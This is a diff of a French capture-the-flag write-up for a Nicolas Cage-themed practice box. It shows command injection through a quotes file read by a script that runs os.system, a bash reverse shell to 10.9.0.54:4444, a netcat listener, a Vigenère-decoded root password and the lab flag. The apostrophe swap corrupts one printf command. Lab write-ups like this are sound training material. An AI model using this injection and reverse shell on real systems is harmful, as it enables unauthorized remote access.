@@ -105,7 +105,7 @@ local: dad_tasks remote: dad_tasks
 396 bytes received in 0.0493 secs (8.03 Kbytes/sec)
 ftp> 221 Goodbye.
 
-   Le fichier que l'on récupère est encodé en base 64, lorsqu'on le
+   Le fichier que lʼon récupère est encodé en base 64, lorsquʼon le
    décode, on a le fichier suivant :
 Dads Tasks - The RAGE...THE CAGE... THE MAN... THE LEGEND!!!!
 One. Revamp the website
@@ -142,13 +142,13 @@ bin\:/usr/bin\:/sbin\:/bin\:/snap/bin
 User weston may run the following commands on national-treasure:
     (root) /usr/bin/bees
 
-   le droit du fichier qu'on a le droit d'exécuter en sudo :
+   le droit du fichier quʼon a le droit dʼexécuter en sudo :
 weston@national-treasure:~$ ls -l /usr/bin/bees
 -rwxr-xr-x 1 root root 56 May 25 23:35 /usr/bin/bees
 weston@national-treasure:~$ ls -l /usr/bin/bees
 -rwxr-xr-x 1 root root 56 May 25 23:35 /usr/bin/bees
 
-   lorsque l'on fait tourner le script :
+   lorsque lʼon fait tourner le script :
 weston@national-treasure:~$ sudo /usr/bin/bees
 
 Broadcast message from weston@national-treasure (pts/0) (Wed Jun 17 21:10:04 20
@@ -160,8 +160,8 @@ Broadcast message from weston@national-treasure (pts/0) (Wed Jun 17 21:10:04 20
 
 AHHHHHHH THEEEEE BEEEEESSSS!!!!!!!!
 
-   quelque chose de plus intéressant, lorsque l'on regarde les fichier
-   appartenant à cage l'autre utilisateur de la machine :
+   quelque chose de plus intéressant, lorsque lʼon regarde les fichier
+   appartenant à cage lʼautre utilisateur de la machine :
 weston@national-treasure:~$ find / -type f -user cage 2>/dev/null
 /opt/.dads_scripts/spread_the_quotes.py
 /opt/.dads_scripts/.files/.quotes
@@ -194,38 +194,38 @@ os.system("wall " + quote)
    et les messages random sont stocké dans
    /opt/.dads_scripts/.files/.quotes :
 weston@national-treasure:~$ cat /opt/.dads_scripts/.files/.quotes
-"That's funny, my name's Roger. Two Rogers don't make a right!" — Gone in Sixty
+"Thatʼs funny, my nameʼs Roger. Two Rogers donʼt make a right!" — Gone in Sixty
 Seconds
 "Did I ever tell ya that this here jacket represents a symbol of my individualit
 y, and my belief in personal freedom?" — Wild at Heart
-"Well, I'm one of those fortunate people who like my job, sir. Got my first chem
+"Well, Iʼm one of those fortunate people who like my job, sir. Got my first chem
 istry set when I was seven, blew my eyebrows off, we never saw the cat again, be
 en into it ever since." — The Rock
 
 [REDACTED]
 
-"Here's something that if you want your father to think you're not a silly ****,
- don't slap a guy across the face with a glove because if you do that, that's wh
-at he will think. Unless you're a noble man or something in the nineteenth centu
+"Hereʼs something that if you want your father to think youʼre not a silly ****,
+ donʼt slap a guy across the face with a glove because if you do that, thatʼs wh
+at he will think. Unless youʼre a noble man or something in the nineteenth centu
 ry. Which I am not." — The Weather Man
-"It's like we're on two different channels now. I'm CNN and she's the Home Shopp
+"Itʼs like weʼre on two different channels now. Iʼm CNN and sheʼs the Home Shopp
 ing Network." — It Could Happen to You
 weston@national-treasure:~$ cat /opt/.dads_scripts/.files/.quotes
-"That's funny, my name's Roger. Two Rogers don't make a right!" — Gone in Sixty
+"Thatʼs funny, my nameʼs Roger. Two Rogers donʼt make a right!" — Gone in Sixty
 Seconds
 "Did I ever tell ya that this here jacket represents a symbol of my individualit
 y, and my belief in personal freedom?" — Wild at Heart
-"Well, I'm one of those fortunate people who like my job, sir. Got my first chem
+"Well, Iʼm one of those fortunate people who like my job, sir. Got my first chem
 istry set when I was seven, blew my eyebrows off, we never saw the cat again, be
 en into it ever since." — The Rock
 
 [REDACTED]
 
-"Here's something that if you want your father to think you're not a silly ****,
- don't slap a guy across the face with a glove because if you do that, that's wh
-at he will think. Unless you're a noble man or something in the nineteenth centu
+"Hereʼs something that if you want your father to think youʼre not a silly ****,
+ donʼt slap a guy across the face with a glove because if you do that, thatʼs wh
+at he will think. Unless youʼre a noble man or something in the nineteenth centu
 ry. Which I am not." — The Weather Man
-"It's like we're on two different channels now. I'm CNN and she's the Home Shopp
+"Itʼs like weʼre on two different channels now. Iʼm CNN and sheʼs the Home Shopp
 ing Network." — It Could Happen to You
 
    On peut donc remplacer le contenu du fichier par un reverse shell
@@ -237,18 +237,18 @@ $ cat > /tmp/shell.sh << EOF
 bash -i >& /dev/tcp/10.9.0.54/4444 0>&1
 EOF
 $ chmod +x /tmp/shell.sh
-$ printf 'anything;/tmp/shell.sh\n' > /opt/.dads_scripts/.files/.quotes
+$ printf ʼanything;/tmp/shell.sh\nʼ > /opt/.dads_scripts/.files/.quotes
 $ cat > /tmp/shell.sh << EOF
 #!/bin/bash
 bash -i >& /dev/tcp/10.9.0.54/4444 0>&1
 EOF
 $ chmod +x /tmp/shell.sh
-$ printf 'anything;/tmp/shell.sh\n' > /opt/.dads_scripts/.files/.quotes
+$ printf ʼanything;/tmp/shell.sh\nʼ > /opt/.dads_scripts/.files/.quotes
 
    et on lance sur notre machine la commande :
    nc -nvlp 4444
 
-   après deux minutes, on a un reverse shell connecté avec l'utilisateur
+   après deux minutes, on a un reverse shell connecté avec lʼutilisateur
    cage
 
    Et on trouve le contenu du flag :
@@ -277,13 +277,13 @@ To - Cage@nationaltreasure.com
 
 Hey Cage!
 
-There's rumours of a Face/Off sequel, Face/Off 2 - Face On. It's supposedly only
+Thereʼs rumours of a Face/Off sequel, Face/Off 2 - Face On. Itʼs supposedly only
  in the
-planning stages at the moment. I've put a good word in for you, if you're lucky
+planning stages at the moment. Iʼve put a good word in for you, if youʼre lucky
 we
 might be able to get you a part of an angry shop keeping or something? Would you
  be up
-for that, the money would be good and it'd look good on your acting CV.
+for that, the money would be good and itʼd look good on your acting CV.
 
 Regards
 
@@ -294,15 +294,15 @@ To - SeanArcher@BigManAgents.com
 
 Dear Sean
 
-We've had this discussion before Sean, I want bigger roles, I'm meant for greate
+Weʼve had this discussion before Sean, I want bigger roles, Iʼm meant for greate
 r things.
-Why aren't you finding roles like Batman, The Little Mermaid(I'd make a great Se
+Why arenʼt you finding roles like Batman, The Little Mermaid(Iʼd make a great Se
 bastian!),
 the new Home Alone film and why oh why Sean, tell me why Sean. Why did I not get
  a role in the
 new fan made Star Wars films?! There was 3 of them! 3 Sean! I mean yes they were
  terrible films.
-I could of made them great... great Sean.... I think you're missing my true pote
+I could of made them great... great Sean.... I think youʼre missing my true pote
 ntial.
 
 On a much lighter note thank you for helping me set up my home server, Weston he
@@ -323,9 +323,9 @@ Buddy, Sean left a note on his desk with some really strange writing on it. I qu
 ickly wrote
 down what it said. Could you look into it please? I think it could be something
 to do with his
-account on here. I want to know what he's hiding from me... I might need a new a
+account on here. I want to know what heʼs hiding from me... I might need a new a
 gent. Pretty
-sure he's out to get me. The note said:
+sure heʼs out to get me. The note said:
 
 haiinspsyanileph
 
@@ -335,7 +335,7 @@ was rather odd. Imagine wearing his ugly face.... I wouldnt be able to FACE that
 !!
 hahahahahahahahahahahahahahahaahah get it Weston! FACE THAT!!!! hahahahahahahhah
 a
-ahahahhahaha. Ahhh Face it... he's just odd.
+ahahahhahaha. Ahhh Face it... heʼs just odd.
 
 Regards
 
@@ -347,13 +347,13 @@ To - Cage@nationaltreasure.com
 
 Hey Cage!
 
-There's rumours of a Face/Off sequel, Face/Off 2 - Face On. It's supposedly only
+Thereʼs rumours of a Face/Off sequel, Face/Off 2 - Face On. Itʼs supposedly only
  in the
-planning stages at the moment. I've put a good word in for you, if you're lucky
+planning stages at the moment. Iʼve put a good word in for you, if youʼre lucky
 we
 might be able to get you a part of an angry shop keeping or something? Would you
  be up
-for that, the money would be good and it'd look good on your acting CV.
+for that, the money would be good and itʼd look good on your acting CV.
 
 Regards
 
@@ -364,15 +364,15 @@ To - SeanArcher@BigManAgents.com
 
 Dear Sean
 
-We've had this discussion before Sean, I want bigger roles, I'm meant for greate
+Weʼve had this discussion before Sean, I want bigger roles, Iʼm meant for greate
 r things.
-Why aren't you finding roles like Batman, The Little Mermaid(I'd make a great Se
+Why arenʼt you finding roles like Batman, The Little Mermaid(Iʼd make a great Se
 bastian!),
 the new Home Alone film and why oh why Sean, tell me why Sean. Why did I not get
  a role in the
 new fan made Star Wars films?! There was 3 of them! 3 Sean! I mean yes they were
  terrible films.
-I could of made them great... great Sean.... I think you're missing my true pote
+I could of made them great... great Sean.... I think youʼre missing my true pote
 ntial.
 
 On a much lighter note thank you for helping me set up my home server, Weston he
@@ -393,9 +393,9 @@ Buddy, Sean left a note on his desk with some really strange writing on it. I qu
 ickly wrote
 down what it said. Could you look into it please? I think it could be something
 to do with his
-account on here. I want to know what he's hiding from me... I might need a new a
+account on here. I want to know what heʼs hiding from me... I might need a new a
 gent. Pretty
-sure he's out to get me. The note said:
+sure heʼs out to get me. The note said:
 
 haiinspsyanileph
 
@@ -405,7 +405,7 @@ was rather odd. Imagine wearing his ugly face.... I wouldnt be able to FACE that
 !!
 hahahahahahahahahahahahahahahaahah get it Weston! FACE THAT!!!! hahahahahahahhah
 a
-ahahahhahaha. Ahhh Face it... he's just odd.
+ahahahhahaha. Ahhh Face it... heʼs just odd.
 
 Regards
 
@@ -413,11 +413,11 @@ The Legend - Cage
 
    Dans le dernier email envoyé par cage à son enfant weston. Il contient
    un chaine étrange : haiinspsyanileph
-   Chaine que l'on peut décoder avec Vignere et la clé face
+   Chaine que lʼon peut décoder avec Vignere et la clé face
 
    On trouve alors la chaine : cageisnotalegend
 
-   c'est peut être le mot de passe root :
+   cʼest peut être le mot de passe root :
 cage@national-treasure:~$ su root
 su root
 Password: cageisnotalegend
@@ -457,7 +457,7 @@ drwx------  2 root root  4096 May 25 23:19 .ssh/
 drwxr-xr-x  2 root root  4096 May 26 08:36 .vim/
 -rw-------  1 root root 11692 May 26 09:16 .viminfo
 
-   Et toujours pareil qu'avec cage, il y a un dossier email_backup dans
+   Et toujours pareil quʼavec cage, il y a un dossier email_backup dans
    lequel on peut trouver le flag :
 root@national-treasure:~# cd email_backup
 cd email_backup
@@ -475,11 +475,11 @@ To - master@ActorsGuild.com
 
 Good Evening Master
 
-My control over Cage is becoming stronger, I've been casting him into worse and
+My control over Cage is becoming stronger, Iʼve been casting him into worse and
 worse roles.
 Eventually the whole world will see who Cage really is! Our masterplan is coming
  together
-master, I'm in your debt.
+master, Iʼm in your debt.
 
 Thank you
 
@@ -491,11 +491,11 @@ To - SeanArcher@BigManAgents.com
 
 Dear Sean
 
-I'm very pleased to here that Sean, you are a good disciple. Your power over him
+Iʼm very pleased to here that Sean, you are a good disciple. Your power over him
  has become
 strong... so strong that I feel the power to promote you from disciple to crony.
  I hope you
-don't abuse your new found strength. To ascend yourself to this level please use
+donʼt abuse your new found strength. To ascend yourself to this level please use
  this code:
 
 THM{8R1NG_D0WN_7H3_C493_L0N9_L1V3_M3}
@@ -520,11 +520,11 @@ To - master@ActorsGuild.com
 
 Good Evening Master
 
-My control over Cage is becoming stronger, I've been casting him into worse and
+My control over Cage is becoming stronger, Iʼve been casting him into worse and
 worse roles.
 Eventually the whole world will see who Cage really is! Our masterplan is coming
  together
-master, I'm in your debt.
+master, Iʼm in your debt.
 
 Thank you
 
@@ -536,11 +536,11 @@ To - SeanArcher@BigManAgents.com
 
 Dear Sean
 
-I'm very pleased to here that Sean, you are a good disciple. Your power over him
+Iʼm very pleased to here that Sean, you are a good disciple. Your power over him
  has become
 strong... so strong that I feel the power to promote you from disciple to crony.
  I hope you
-don't abuse your new found strength. To ascend yourself to this level please use
+donʼt abuse your new found strength. To ascend yourself to this level please use
  this code:
 
 THM{8R1NG_D0WN_7H3_C493_L0N9_L1V3_M3}
